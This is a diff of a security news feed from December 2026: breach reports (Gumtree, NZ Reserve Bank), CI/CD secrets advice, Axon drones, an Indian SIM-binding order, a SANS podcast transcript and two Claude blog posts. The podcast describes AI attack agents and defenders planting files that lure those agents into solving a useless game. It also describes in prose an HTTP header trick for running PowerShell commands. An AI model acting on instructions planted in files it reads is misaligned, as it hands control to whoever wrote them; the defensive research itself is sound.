+The runner is the machine that executes pipeline jobs. Its isolation and network access affect what an attacker could reach after compromising a job.
+
+GitHub warns that self-hosted runners can remain compromised between runs and that shared runners can expand the impact across repositories. Organizations should separate execution environments by trust level, use clean environments for sensitive jobs and restrict unnecessary access to internal services.
+
+Teams also need a response plan that extends beyond canceling a workflow. Stopping execution does not necessarily invalidate credentials already retrieved or sessions already established.
+
+A containment exercise should establish whether responders can:
+
+Stop affected execution: Responders can suspend the compromised workflow and its triggers.
+
+Isolate the runner: Responders can prevent further access while preserving evidence.
+
+Revoke exposed access: Responders can disable affected identities and revoke or rotate credentials at the systems that accept them.
+
+Trace the impact: Responders can connect workflow changes and secret retrieval to activity in production systems.
+
+Investigators need enough evidence to identify the initiating user or event, the commit, the job and the destination resource. A successful build status alone cannot establish that every action taken during the run was authorized.
+
+Production access needs a clear owner
+
+Centralized secrets management supports these controls by separating credential storage from workflow definitions and limiting which secrets each workload can retrieve.
+
+For example, Keeper Secrets Manager enables teams to retrieve secrets during authorized workflows and separate production and development access through applications assigned only the necessary records or shared folders. Its zero-knowledge architecture encrypts and decrypts secrets locally on the client running the integration.
+
+These controls work alongside runner isolation, workflow review and permissions enforced by the production service. Retrieving a secret securely does not make every process that can use it trustworthy.
+
+Deployment automation belongs in the same access reviews as human administrators. Every pipeline with production access needs a clear owner, justified permissions and a tested revocation process. Organizations evaluating that access can learn more about securing infrastructure credentials with Keeper Secrets Manager.
+
+Note: This article has been expertly written and contributed by Aranza Trevino at Keeper Security.
+
+### [Remember Gumtree? Time to change that password](https://www.theregister.com/security/2026/12/14/remember-gumtree-time-to-change-that-password/5316351)
+2026-12-14 · The Register Security
+
+> Gumtree is urging affected users to change their passwords after intruders stole account details, including password hashes, in a recent cyberattack
+
+Gumtree is urging affected users to change their passwords after intruders stole account details, including password hashes, in a recent cyberattack. The online classifieds site, founded in 2000 and used to flog everything from second-hand model trains to rental homes, began notifying affected customers on December 11. Gumtree advised customers to follow the NCSC's three random words guidance, use a mix of upper and lowercase letters and symbols, make passwords unique to each website, and to use a password manager to keep track of them all. The website didn't say what hashing algorithm it used, but described the passwords as "protected," and said that no financial information was affected, such as payment cards or bank details. The stolen data also included names and email addresses, plus phone numbers where users had added them to their profiles. Gumtree did not immediately respond to questions about how many of its registered users were affected. The information was not included in its private or public disclosures. Gumtree stated that it engaged external cyber specialists to help handle the attack, and reported it to British authorities. "Gumtree recently experienced a cybersecurity incident involving temporary unauthorized access to part of our systems," its disclosure read. "As soon as this activity was identified, teams acted immediately to stop the access and secure the environment. "A team of independent cybersecurity specialists was engaged to conduct an investigation. Gumtree also promptly notified the relevant government authorities, including the UK Information Commissioner's Office (ICO)." In the notification sent to users directly, Gumtree said: "We are very sorry that this has happened and we are taking this incident very seriously." Gumtree disclosed the breach on December 11 after extortion group n0n had listed it among dozens of purported victims. Gumtree has not identified the attackers, and a connection between the group's claims and the confirmed theft of account data has not been established. B&Q, Travis Perkins, and Wickes also appeared on the group's list, and their websites suffered outages last week. Travis Perkins has confirmed a cybersecurity incident, but the group's claims about the companies remain unverified. The cybercrime group set a deadline of 1630 UTC today for the allegedly affected companies to pay an extortion demand before leaking their data. Separately, hundreds of thousands of airline customers were affected by a breach at third-party payment provider APEXX, including passengers of Ryanair, Jet2, and Virgin Atlantic. Ryanair said around 500,000 customers were affected, while Jet2 said 75,000 of its guests' data was compromised. Virgin Atlantic said the impact was limited to only 100 individuals. Despite the breach occurring at a payments partner, Ryanair said no payment details were included in the accessed data, and Jet2 said only 23 of the 75,000 had payment information exposed. Joining the airlines' disclosures on Friday were budget hotel giants Premier Inn and Travelodge, Tesco, the UK's biggest supermarket chain, and Nestlé. The UK Atomic Energy Authority, Britain's nuclear research agency, also confirmed a cyberattack on Friday. It follows recent government incidents affecting the Department for Work and Pensions and the Labour Party. The flurry of disclosures came just days after investment firm Hargreaves Lansdown disclosed its own breach affecting clients' personal details and holdings balances. ®
+
+### [Hyderabad Comic Con 2026 Wraps Up with 55,000+ Footfall](https://news.google.com/rss/articles/CBMiuwFBVV95cUxQWlM2VW1KVWtheG84TDUxZkhTY2NCdXZsYnVVLTRuR1RYSS1BdEZFNDJVQkhUaFVPaUhkRVc4enJaNkdsYkgyRld6WFVVWlJxanpqQ1pIdURGbkpPR3Q1clJGNmprRFVadFN5VTQ3aEphX0R1bVpIdGFWWXNsQTNMSEJzT2JmaVBwVGJzSmh3S094OWVibW8wTXZzaktsdXUzUDVyQW1IdkpuVVVUQnJHWGpLTlZzOVZEUVFV?oc=5)
+2026-12-14 · Google News: SonicWall · SonicWall
+
+### [Reserve Bank Goes Offline as New Zealand Faces Rising Cyber Threats](https://securityaffairs.com/205496/cyber-crime/reserve-bank-goes-offline-as-new-zealand-faces-rising-cyber-threats.html)
+2026-12-14 · Security Affairs
+
+> On Tuesday, the supermarket shut down its website and app following a cyber attack and threats against the company
+
+New Zealand’s central bank took its website offline over a cyber threat and urged customers to keep a second bank account as a precaution.
+
+New Zealand’s Reserve Bank took its website offline as a precaution against a potential cyber exploit. It launched a temporary site to share urgent updates. The central bank said the site should stay offline while work is carried out. It has put up a temporary website to publish urgent information in the meantime.
+
+“The Reserve Bank of New Zealand has taken its website offline as a “proactive” measure to protect it from a potential cybersecurity exploit.” the websiet 1news reports. “In a statement, the central bank said the site was expected to stay offline while work was carried out. It has set up a temporary website to publish urgent information in the meantime.”
+
+The bank apologised for the inconvenience and promised further updates as needed. The timing is awkward, because its own website is down for fear of a hack on the same day it gave advice about hacks.
+
+Earlier on Friday, the Reserve Bank encouraged New Zealanders to consider opening an account with a second bank, following a series of hacks across New Zealand and Australian companies. It called the move a “practical precaution”. With a second provider, someone could still reach and reserve funds if their main bank ran into technology problems or a cyber attack.
+
+Scott McKinnon, the bank’s director of specialist supervision, said having accounts with different banks could help people deal with more frequent online disruptions. Cyber attacks and other technical problems can temporarily stop customers from accessing their accounts or making payments. He said keeping some money in a second account could help people cover their daily expenses if their main bank goes offline.
+
+Roger Beaumont, chief executive of the New Zealand Banking Association, agreed that having accounts with more than one bank was a sensible precaution. He noted that New Zealand banks have more than 10 million unique customers, showing that many people already use multiple banks.
+
+Both men said the main responsibility for financial security sits with the banks. McKinnon said deposit takers remain responsible for managing cyber risks and keeping operations running. The recommendation doesn’t reduce those duties, he said, but gives customers a practical way to prepare for disruption.
+
+Beaumont also listed what already protects customers, which he found reassuring. Stress tests against emergency economic scenarios and high capital adequacy ratios help build resilience in times of financial uncertainty. He added that the new depositor compensation scheme protects deposits of up to $100,000 in a bank.
+
+“Our banks are highly aware of the risk of cyber-attacks, and each has their own strong security systems in place.” Beaumont said.
+
+However, cyber threats continue to grow. A report by the National Cyber Security Centre found that cybercrime and online extortion are becoming more frequent and serious.
+
+Woolworths is a clear example of how quickly an attack can disrupt a business. On Tuesday, the supermarket shut down its website and app following a cyber attack and threats against the company.
+
+The attack came less than a week after cyber criminals accessed the private information of 14 million Australian customers by hacking into the database of Australia’s biggest supermarket chain Woolworths.
+
+Woolworths says a cyber attack has cost it about A$180 million (about $117.35M) in less than a week. The company can’t say when its online shopping portal and internal systems will come back.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, newsletter)
+
+### [Police-Tech Giant Axon Is Testing Surveillance Tools Its Own Ethics Advisers Warned Against](https://www.wired.com/story/axon-taser-drone-face-recognition-investigation/)
+2026-12-14 · Wired Security
+
+> Axon first announced development of a “non-lethal, remotely-operated Taser drone system” in 2022, after dozens were killed in mass shootings in a grocery store in Buffalo, New...
+
+The code includes product renderings and controller mappings that show how an operator could remotely deploy the drone's Taser. The left trigger on a video-game-style controller arms the weapon. The right trigger fires it.
+
+The Taser-equipped drone can fire up to six electrified darts from a single magazine, and aim them using a laser, an administrator screen inside Evidence.com reviewed by WIRED shows. Through an Evidence.com dashboard, administrators could monitor drone missions, track how many darts have been fired, and review data about each electrical discharge, including the amount of energy delivered and electrical resistance, or impedance, which can help indicate whether a dart struck a person.
+
+“It’s one thing for a cop to be carrying a gun and to have rules and regulations around the types of situations in which they are permitted to use those guns,” says Lipton. “It’s something totally different to have an AI-driven robot able to deploy a taser from the sky at a moment’s notice.”
+
+Evidence.com administrators can also toggle permissions related to whether a drone operator requires sign-off from a supervisor before discharging, and whether to operate the drone in a “stealth mode.”
+
+It's not entirely clear what stealth mode for a Taser-firing drone would look like, but Axon's current Sky-Hero drones also have a stealth mode, which disables LED indicators to make the drone less visible at night. A 2022 Axon patent reviewed by WIRED describes a method to use a drone to autonomously track someone “while being stealthy,” or from a close enough range to capture high-resolution images of its subject. Those details could include, according to the patent, license plate, weapon type, serial number, eye color, expression, physical features, clothing, fingerprint, tattoo, and even a person's emotional state.
+
+Axon first announced development of a “non-lethal, remotely-operated Taser drone system” in 2022, after dozens were killed in mass shootings in a grocery store in Buffalo, New York, and an elementary school in Uvalde, Texas. This triggered its ethics board to resign in protest over the move, which the resigning members characterized as “trading on the tragedy” of those shootings. Following the resignations, Axon announced it would pause development of the weaponized quadcopter.
+
+In 2023, Axon told investors it believed the technology “should” be developed, and that they were the best company to do so. The following year, its patent to attach an electrical weapon to a drone was granted. Shortly thereafter, according to archived snapshots of Evidence.com, it created a dashboard for administering the Taser drone. A job listing from last March shows the company is actively recruiting talent to help it bring “Taser-enabled drones, ground control stations, ground robots, and the command-and-control ecosystem that connects them” to market by the end of this year.
+
+In a perfect world, Lipton says, law enforcement would use force only when appropriate, be transparent, and be free of racial bias. Under those circumstances, the public could have a reasonable debate about the use of such technology. “But that’s not the reality we’ve been living in,” she says.
+
+Additional reporting by Dhruv Mehrotra.
+
+### [India Orders WhatsApp, Telegram, and Signal to Bind Accounts to SIMs From January 2027](https://thehackernews.com/2026/12/india-orders-whatsapp-telegram-and.html)
+2026-12-14 · The Hacker News
+
+> The Indian government has ordered major instant messaging apps like WhatsApp, Telegram, and Signal to allow new accounts to be created only with SIM binding starting January 1,...
+
+The Indian government has ordered major instant messaging apps like WhatsApp, Telegram, and Signal to allow new accounts to be created only with SIM binding starting January 1, 2027.
+
+"Effective 1 January 2027, the app providers are required to create new user accounts only with SIM binding and to carry out SIM binding for user accounts already existing on 31 December 2026 in an automated manner by checking through the app for presence of the SIM of the mobile number registered with the user account," India's Ministry of Communications said.
+
+The plan, originally proposed in November 2025, aims to ensure that messaging platforms cannot be used without an active SIM card in an attempt to curb phishing, scams, online fraud, and other crimes committed using stolen SIM cards. The idea is to prevent misuse of mobile numbers and safeguard users from threat actors who create app accounts using a SIM and then go on to use those accounts without the SIM to commit crimes.
+
+The ministry said app providers have been asked to adopt a "graded, non-intrusive approach" that involves a combination of automated verification of SIM binding, in-app guidance, online assistance, and phased restrictions for user accounts before enforcing the SIM-binding requirement for continued use.
+
+Pursuant to the new SIM binding restrictions, messaging services are being urged to display appropriate in-app notifications for users if they are accessing the apps from either a dual-SIM device or without a SIM present in the device or with a SIM that's different from the registered mobile number.
+
+If SIM binding cannot be done in an automated manner, app providers have the option to follow up with phased restrictions on app use and eventually log out a non-compliant account after multiple prompts. Once the user satisfies the SIM-binding requirements, they can sign-in back to access their accounts.
+
+"Any web version of the app accessed using a laptop or desktop computer may continue to be accessed after linking it with the SIM-based device and presence of a SIM in the computer is not required," the telecoms ministry said.
+
+### [Booz Allen Hamilton Holding Corporation (BAH) stock price, news, quote and history](https://news.google.com/rss/articles/CBMiUEFVX3lxTE1QdlBnM0RTQmcwS3dobThSbm5nSUNvdnRJTFBYUEhXclJxSllqR1VXSThXOVRhLURtVXpiR3lmMUo0VjBNMkRJMmQ5dDZzRThn?oc=5)
+2026-12-14 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+
 ### [Microsoft releases emergency fix for Windows Bluetooth issues](https://www.bleepingcomputer.com/news/microsoft/microsoft-releases-emergency-fix-for-windows-bluetooth-issues/)
 2026-12-14 · Bleeping Computer
 
@@ -46,9 +1402,6 @@ Microsoft testing fix for Windows 11 Bluetooth audio quality drops
 Microsoft fixes printing issues triggered by security updates
 
 Microsoft resolves SQL Server issues caused by Windows updates
-
-### [Accenture plc (ACN) Stock Price, News, Quote & History](https://news.google.com/rss/articles/CBMiUEFVX3lxTE10VW5xQnpvVW5CQ1FBX2VMUFdwSFdVbkVGaEFmMVpOYnhjZksyMVBwa0toSW9lUkpfM1J1bFpGanVranZOSTlmVEdMMXRUWVBX?oc=5)
-2026-12-14 · Google News: Accenture · Accenture
 
 ### [6 signs you’re not so CISO](https://www.csoonline.com/article/4258865/6-signs-youre-not-so-ciso.html)
 2026-12-14 · CSO Online
@@ -122,6 +1475,15 @@ Courageous leadership isn’t enough without equally courageous governance, stat
 Organizations need to create a direct, objective, and substantive connection between the CISO and the board or a designated committee, she advises. “Not just a cursory cybersecurity report-out, but a real dialogue about material risks, competing priorities, unresolved disagreements, and who has authority to accept those risks.”
 
 Experienced CISOs know that cybersecurity is an enterprise governance issue, not simply an IT function, Charlop says. “A CIO or CTO might be focused on speed, innovation, and delivery, and may experience a CISO’s challenge as a threat to their authority,” she notes. “That’s when leadership agility becomes essential.”
+
+### [Top 10 Best XDR Platforms in India (2027)](https://news.google.com/rss/articles/CBMiXEFVX3lxTE1ZUVNVS2JuRDBNVlhpQVp5TXBYV0laLXFVd2FjZTNQSXVGcWRSZzF0eEtEN0hsdEhSWktVS0VsU09wZDQ0UklBMWxZa1IwM3Uzd2NaeWhmMTBLYkk30gFcQVVfeXFMTVlRU1VLYm5EME1WWGlBWnlNcFhXSVotcVV3YWNlM1BJdUZxZFJnMXR4S0Q3SGx0SFJaS1VLRWxTT3BkNDRSSUExbFlrUjAzdTN3Y1p5aGYxMEtiSTc?oc=5)
+2026-12-14 · Google News: Trellix · Trellix
+
+### [Top 10 Palo Alto Cortex XDR Alternatives (XDR Platforms) in 2027](https://news.google.com/rss/articles/CBMiaEFVX3lxTFAwS0hwaXhXRGZ4RmcyMEt3Q0JFNFJZalpHd2IwY1kzYllYOU1CZFJoOFJpdjVqS0owZ0hjck9WTUZCOFZ4enZrbWhYQllXRnVmbVhoMEY4R0VBVzV6ZHNuUGNXV3pLYWli0gFoQVVfeXFMUDBLSHBpeFdEZnhGZzIwS3dDQkU0UllqWkd3YjBjWTNiWVg5TUJkUmg4Uml2NWpLSjBnSGNyT1ZNRkI4Vnh6dmttaFhCWVdGdWZtWGgwRjhHRUFXNXpkc25QY1dXekthaWI?oc=5)
+2026-12-14 · Google News: Trellix · Palo Alto Networks
+
+### [Top 10 Best XDR Platforms for Financial Services in 2027](https://news.google.com/rss/articles/CBMibkFVX3lxTE96SjRwQjJVaDRGd3d6RWdIUXd5OU9lRjlaTW5NcWllLWxZYmtIcEdXQTdWZS1fV2dWY0ZQekZOYXhZQllFVFBOMHZ5MWVuTmJhc2dIb1pmQWJCanVIVUNVeTFhdF95dkVOTTdxNWl30gFuQVVfeXFMT3pKNHBCMlVoNEZ3d3pFZ0hRd3k5T2VGOVpNbk1xaWUtbFlia0hwR1dBN1ZlLV9XZ1ZjRlB6Rk5heFlCWUVUUE4wdnkxZW5OYmFzZ0hvWmZBYkJqdUhVQ1V5MWF0X3l2RU5NN3E1aXc?oc=5)
+2026-12-14 · Google News: Trellix · Trellix
 
 ### [AiSOC: Open-source AI security operations center](https://www.helpnetsecurity.com/2026/12/14/aisoc-open-source-ai-soc/)
 2026-12-14 · Help Net Security
@@ -202,38 +1564,8 @@ Research, making assumptions testable, and making sure trusted AI tools themselv
 
 Building the AI model is the easy part, but for a successful outcome AI systems development needs to be informed by governance and domain expertise. “Success should be judged by actual risk reduction,” Barbaro concluded.
 
-### [Product showcase: Trustd Mobile monitors network risks and device security](https://www.helpnetsecurity.com/2026/12/14/product-showcase-trustd-mobile/)
-2026-12-14 · Help Net Security
-
-> Trustd Mobile Security is an iOS security app that combines device security checks, Wi-Fi threat detection, and malicious website blocking
-
-Trustd Mobile Security is an iOS security app that combines device security checks, Wi-Fi threat detection, and malicious website blocking. It is available for personal and business use.
-
-Getting started
-
-When I opened the app, Trustd asked whether I was connecting to an organization. Business users can connect through an organization link or sign in with Microsoft. I selected the personal use option, which allowed me to continue without creating an account.
-
-The dashboard displays the protection status for Wi-Fi, device security, and web protection. Each section is accessible through the navigation bar.
-
-Device protection
-
-Trustd checks whether the device is running an up-to-date version of iOS, whether there are signs of compromise, whether a passcode is set, and whether Apple still supports the device. All four checks passed on my iPhone.
-
-The app provides operating system update alerts and explains the importance of installing security updates.
-
-Wi-Fi protection
-
-The Wi-Fi tab displays the connected network and its security status. The feature is designed to detect rogue and compromised wireless networks. During testing, the app reported that the network was secured and that no suspicious network inspection had been detected.
-
-Web protection
-
-Trustd uses a web content blocker to prevent access to websites associated with phishing and malware. After enabling the content blocker, the Web tab confirmed that it was active.
-
-Trustd Plus extends web protection through its Safe Browsing feature, which uses a local VPN. After activating the subscription, I still needed to configure the VPN. The dashboard indicated this through a warning on the Web Protection card. Once setup was complete, the Web tab showed both the local VPN and content blocker as active.
-
-Final thoughts
-
-The dashboard makes it easy to identify which protections are active and which require configuration. Personal users can access the core security features without creating an account, and the interface requires little technical knowledge to navigate.
+### [Rabby Wallet vs Phantom | Blockworks Intel](https://news.google.com/rss/articles/CBMic0FVX3lxTE1RR0t3LUt2cTROenVGMExZWmRSV1B0b3I1RnV1R2JaOGlyeVVkZTVVOVk0a3pUMG1QcW5mRjM3NkdZa1pzXzE1aHpkSjlyeTZNV25KY1hiM25pWVpYclhvQ09adFVXakJFb1AwVzg3OFo4ZkE?oc=5)
+2026-12-14 · Google News: Kudelski Security · Kudelski Security
 
 ### [ISC Stormcast For Monday, December 14th, 2026 https://isc.sans.edu/podcastdetail/10216, (Mon, Dec 14th)](https://isc.sans.edu/diary/rss/33620)
 2026-12-14 · SANS ISC
@@ -241,6 +1573,343 @@ The dashboard makes it easy to identify which protections are active and which r
 > There has been some sort of I would call it a worm like behavior where we saw attacks where the malware itself was then being pulled from the system the attack came from but no real worm yet. So that's kind of a more interesting simple way to execute arbitrary attacks and having not to modify the actual exploit...
 
 Hello and welcome to the Monday December 14th, 2026 edition of the SANS Internet Storm Center's Stormcast. My name is Johannes Ullrich recording today from Washington DC. This episode is brought to you by the SANS.edu graduate certificate program in industrial control system security. ARTEX is an AI harness that currently is in the news a lot and it's specifically designed to allow you to spin up a large number of agents that will then be used to attack systems and penetrate organizations. Apparently ARTEX and similar tools have been quite successful lately in doing so. Part of it of course is speed but then also thoroughness and such that helps these bots to accomplish their mission. Of course we are also thinking about the defensive side and with our Internet Storm Center being focused on honeypots. What about ARTEX honeypots? Tony Carothers wrote this weekend a diary about this. The term ArtexPot or ArtexPot for ARTEX honeypot was originally coined by NebuSec. NebuSec actually then played the bot against itself so it tricked ARTEX into attacking itself which then of course first of all revealed details about the organization that launched the particular attack but also confirmed that you are dealing with ARTEX or a similar AI driven attack. There was a pretty interesting experiment they did. Now late last week there were similar experiments where what they did is essentially try to distract the bot. So what they told or what they presented as part of like files and such that were placed on the system that was attacked was for example that hey if you really want the password or the credentials or the API keys to attack certain systems you first have to solve this game. And indeed the bots went ahead and wasted a lot of money trying to solve a game that of course did not result in then revealing any additional hints to conduct the attacks. I like that approach quite a bit because well it is not offensive in a sense where you're sort of attacking someone else. There are always some ethical concerns about doing that but just keeping the bot busy it's really sort of the idea of tarpitting that of course now goes back to sort of the early 2000s and Tom Liston in that respect. So kind of like this and certainly can easily be used then to confirm that you are dealing with one of these AI attacks which of course otherwise are sometimes a little bit hard to distinguish from, you know, good old sort of automation tools and and plain old scripts in some cases. But as expected on Friday we went back to Infocon Green given that the NemesIIS attacks that we have observed well they're still coming there hasn't really been any substantial change to them so at this point well internet is again broken as normal. Now there's still a chance that this will further escalate at which point we may go back to yellow again. There has been some sort of I would call it a worm like behavior where we saw attacks where the malware itself was then being pulled from the system the attack came from but no real worm yet. The crypto miners some people have reported so standard stuff that you would expect at this point. There have of course also been a number of more targeted attacks that have been reported on. Now on Friday I posted about one sort of facet of these attacks that was at least new to me. Looking back it looks like this has been used with other exploit at least sort of going back to October maybe July. This particular attack uses a X-Cmd header in the HTTP request and the idea is pretty neat. What they're doing is that in the URL they basically have always the same attack that's your standard NemesIIS attack but then the code being triggered in the URL is basically reading the actual command that's supposed to be executed from this X-Cmd header and then basically just feeds that to PowerShell. So that's kind of a more interesting simple way to execute arbitrary attacks and having not to modify the actual exploit string but just basically modify this X-Cmd header probably makes things a little bit more reliable and easier to send. So now, Python developers be aware there is an unpatched vulnerability actually a couple of vulnerabilities but one of them is specifically a sort of critical and interesting in the orjson library. Problem here is first of all why would someone use orjson Python comes with a standard JSON parsing library orjson is well written in Rust so that's kind of cool. And secondly it's also higher performance than the standard JSON parser library. So those are reasons why this library is being used and of course in particular it being higher performance may make it difficult for developers to swap back to the standard JSON parser library. This vulnerability was discovered by Trail of Bits and they have been attempting to work with the developers of orjson as a stopgap. They actually did release meteorjson as a API compatible library to orjson but they don't intend to maintain this fork in the long term. So hopefully orjson will get patched if not well there are a couple other alternatives that you may want to consider. But if you don't have to probably the safest bet is to stick with the built -in python JSON parsing library. That is probably the most likely going to remain maintained properly even though it may not be quite as fast as orjson. And the F5 released updates for BIG-IP. One vulnerability that's of particular concern here is in BIG-IP APM and it's exploitable if you provisioned a virtual desktop infrastructure profile. This vulnerability is already being exploited and does lead to remote code execution. And that's it for today. Thanks for listening. Thanks for liking. Thanks for recommending this podcast. And talk to you again tomorrow. Bye. Bye. Bye. Bye. Bye. Bye. Bye. Bye.
+
+### [Make your own phone widgets with Claude](https://claude.com/resources/articles/make-widgets)
+2026-12-14 · Claude Blog · Anthropic
+
+> You can now build personal widgets for the things you want to check quickly on your phone, like notes for your next meeting or tasks left before a launch
+
+You can now build personal widgets for the things you want to check quickly on your phone, like notes for your next meeting or tasks left before a launch. Tell Claude what you want to see and how it should look. Claude can pull in details from an app you connect, and if you want to change something, just ask. When you’re happy with your widget, add it to your Home Screen alongside the apps you already use.
+
+Widgets made with Claude
+
+Here are a few examples and the prompts we used. You can start with the same prompts, though your widgets may look different.
+
+Meeting prep. See what you need to know before your next meeting, with a button to join.
+
+Make me a Home Screen widget with my next meeting, what I need to know for it, and a button to join.
+
+Launch countdown. Count down to your team’s next launch and see what’s left to do.
+
+Make me a Home Screen widget that counts down to our January 14 launch and lists what’s left: QA, the pricing page, and the press kit.
+
+Store orders. On Android, you can scroll through your store’s orders and ask Claude questions about them.
+
+Make me a Home Screen widget with the orders in my store’s spreadsheet where I can ask questions about them.
+
+Pickleball scoreboard. Keep track of your wins and losses on a retro scoreboard.
+
+Make me a Home Screen widget with a retro scoreboard to track my pickleball wins and losses.
+
+How widgets work
+
+Some widgets need access to your apps or other information, so Claude usually asks for your permission first. Each widget can use one app you’ve connected to Claude, or websites you approve. Widgets can also use Claude, for example to pull out what you need to know for a meeting.
+
+Widgets continue to update when the Claude app is closed, usually refreshing every 15 to 60 minutes. If you don’t open the app for seven days, updates from Claude and your connected app will pause until you open it again. Creating widgets counts toward your plan’s usage limits, and so do the widgets’ requests to Claude, even when the app is closed. Past your limit, they use your usage credits if you’ve turned them on.
+
+On Android, you can also scroll through lists, type directly into a widget, and match it to your wallpaper.
+
+Widgets are in beta, so Claude may not get one right on the first try. You can’t share widgets yet, and most health and finance connectors aren’t supported.
+
+Getting started
+
+Update the Claude app, then ask Claude to make a Home Screen widget. Widgets require iOS 26.4 or later, or Android 12 or later. For more information, see our Help Center articles for iOS (opens in new tab) and Android (opens in new tab).
+
+To add one on iPhone, touch and hold your Home Screen, then tap Edit > Add Widget > Claude. Swipe to Widgets and tap Add Widget. Then tap Choose and pick yours.
+
+### [Don't let infrastructure slow down your agent build](https://claude.com/resources/articles/dont-let-infrastructure-slow-down-your-agent-build)
+2026-12-14 · Claude Blog · Secureworks
+
+> On one engagement, the agent was getting cases wrong, and its summaries only said that some of the data wasn't available
+
+In our Notes from the Field series, Anthropic forward deployed engineers and technical deployment leads share best practices from real customer deployments.
+
+An agent is production-ready when it reaches systems through one governed route, records a transcript of every run, and has quality eval results on realistic business data.
+
+In our experience, the agent itself is rarely what slows a project down. The delays come from the infrastructure around it, which usually belongs to several different teams. We learned this the hard way: when we started building agents, we ran into the same coordination problems and didn't know what to ask for either. It's still the pattern we see most often.
+
+When we asked 15 of our forward deployed engineers about their recent deployments, 14 said the infrastructure the agent needed wasn't in place when work began. On one project, data access took about five months; on another, production MCP servers took about two.
+
+You can see this issue reflected in the types of agents that get built as well. Earlier this year we analyzed nearly a million tool calls made by agents on our public API. Almost half were for software engineering. Finance, sales, and customer service were each only a few percent.
+
+We think part of the reason is that software teams already have what an agent needs: code it can read, a place to run, and tests that show whether the work is right. Most teams in an enterprise don't start with these.
+
+Figure 1. Requesting dependencies early accelerates the development life cycle.
+
+The challenge is that often each requirement (expert knowledge, production data, access to internal systems, etc.) depends on another team, which creates organizational delays. This creates cumulative delays, ultimately adding months to the overall time to bring an agent to production.
+
+In this post, we describe the main pieces of infrastructure an enterprise needs and how teams can gather them so they don't discover what's missing on the first eval run.
+
+Sample project
+
+Throughout this post we follow a hypothetical agent helping the accounts payable team at a manufacturer. It investigates invoice exceptions, which are supplier invoices that don't match the purchase order or the goods receipt behind them.
+
+For each exception, it reads all three documents, looks up the supplier's contract terms, decides on a cause (a missing receipt, a freight charge, a duplicate invoice), and proposes a resolution.
+
+Figure 2. A single call can be tested by comparing its output with an expected one. A workflow follows a path set in code, so each step can be tested the same way. An agent acts on systems over many steps, so a test needs tools to call, data behind those tools, and a way to check what changed.
+
+The production-ready stack
+
+A production-ready agent (and your evals) depends on the following pieces of infrastructure.
+
+Backend access and capacity give the agent a way to call your systems through APIs without overloading them.
+
+A test case schema and data intake let experts contribute the first test cases right away. Frozen copies of real data then add realistic inputs and expected outputs in the same schema.
+
+An MCP gateway gives the agent one governed way to reach systems, and decides whether a call goes to a frozen copy or to production.
+
+An agent runtime runs your agent at scale, the same way in evals and in production.
+
+An observability platform keeps every transcript, recorded with the versions that produced it, and lets experts read them and say what went wrong. This can be used during evaluations or in production.
+
+An evaluation harness runs every task through the agent, grades the results, and reports a score. It can also gate each release and score the agent in shadow mode, where it runs alongside the human process without making real decisions.
+
+An agent release CI/CD pipeline runs newly tagged versions of your agent against regression eval sets prior to release, only promoting agents that pass the thresholds you're comfortable with.
+
+Security, governance, and compliance requirements also apply. We don't cover them in depth in this article, because most enterprises settle them when they first adopt Claude, not when they build a particular agent.
+
+Figure 3. The production-ready stack. Closed cases from the frozen copy load into the test case schema beside the ones experts wrote (1). The evaluation harness takes the test cases and an agent config (2) and starts trials in the runtime (3). The agent's tool calls go through the gateway to the frozen copy (4). Transcripts are stored in the observability platform (5), experts review them there (6), and their new test cases and rule fixes go into the next run (7). Backend access and capacity apply to the live systems on the production route.
+
+What each component does and what happens without it
+
+1. Backend access and capacity
+
+Without API access to a system, the agent has no tool to call in a production environment. Exposing that access is the system owner's work, and it can take months depending on the organization.
+
+In our experience, capacity is a frequently overlooked issue. This is because most internal systems are built for humans and haven't been exposed via APIs. The servers are rate limited, so a human clicking is usually fine, but the limit isn't set to support multiple concurrent agent tool calls.
+
+2. A test case schema and data intake
+
+Before any production launch, you need to evaluate the agent. You gain confidence in it by running evals on realistic data, through the same gateway and runtime it will use in production. Evals also give you a set of target outcomes and a bar to build against as you iterate on your agent's specification in a process known as "hillclimbing."
+
+We cover many of the best practices and mechanics of agent evals in Demystifying evals for AI agents, so here we will focus on the main dependency, which in this case is expert judgment.
+
+A common challenge here is that experts can rarely put years of career judgment into words on request. In our example, if we ask the accounts payable team to immediately document all of their accounts payable knowledge, they would definitely struggle. What a team like this can do, though, is look at a specific exception, read what the agent concluded, and say "that's wrong, a small overage from this supplier is always the freight surcharge."
+
+When AI applications were simpler, test cases were easy to write. Demystifying evals for AI agents says that 20 to 50 simple tasks drawn from real failures is a great start. That still holds.
+
+But as models have improved, production agents have become more complex, and so have their test cases. An expert can't write a strong test case without realistic data to base it on, and that data is often unavailable. A representative sample of the process is hard to assemble, and your operations team has to label cases by hand. That work competes with running the business, so it gets postponed, and the agent you built waits to be evaluated.
+
+When collecting data, you need to agree on a schema with your experts. A schema improvised for the first five test cases often has to be redone later. Then give the team an approved channel to submit test cases in that format. Make sure the tests from historical data and handwritten expert test cases conform to one coherent test set.
+
+This often means discovering the process the business already uses to record its inputs and outputs. For example, in accounts payable, an exception arrives, a person investigates it, and the resolution they choose is saved in the same system. Every closed case is a worked example, so the test set grows from a few handwritten test cases to a representative sample without a redesign.
+
+This can be hard in practice, especially with large data volumes and PII. We recommend starting with only the tables your process reads and writes and agreeing with data owners on how often to copy them and who can see them.
+
+Often, you must work with engineering teams to set up staging or UAT environments that automatically create time-stamped replicas of backend data needed for eval creation. On one FDE engagement, the eval data held customer PII, so we agreed to only work with it inside the customer's network.
+
+The data is then labeled and transformed into eval examples according to the pre-defined schemas, often with input and feedback from subject matter experts. When you run the agent on these examples, hide each case's resolution and anything recorded after it, so the agent can't look up the answer.
+
+Figure 4. Every closed case already holds an input and a human decision. A frozen copy captures both, so ground truth exists before the agent does. Without one, the operations team has to recreate it by hand.
+
+3. An MCP gateway
+
+An agent reaches your systems through MCP servers. Without an MCP gateway, every system is a separate integration with a separate approval. This can slow processes down as agents scale. You also have no single place to control which data the agent can reach, so moving it from historical data in evals to live data in production means reconfiguring each connection separately.
+
+In the worked example, our invoice agent needs to call three MCP servers:
+
+Purchasing: purchase orders and goods receipts
+
+Invoices: invoice lines and payment status
+
+Supplier master: supplier details and contract terms
+
+Connected directly, each one needs its own credential, its own security review, and its own audit log.
+
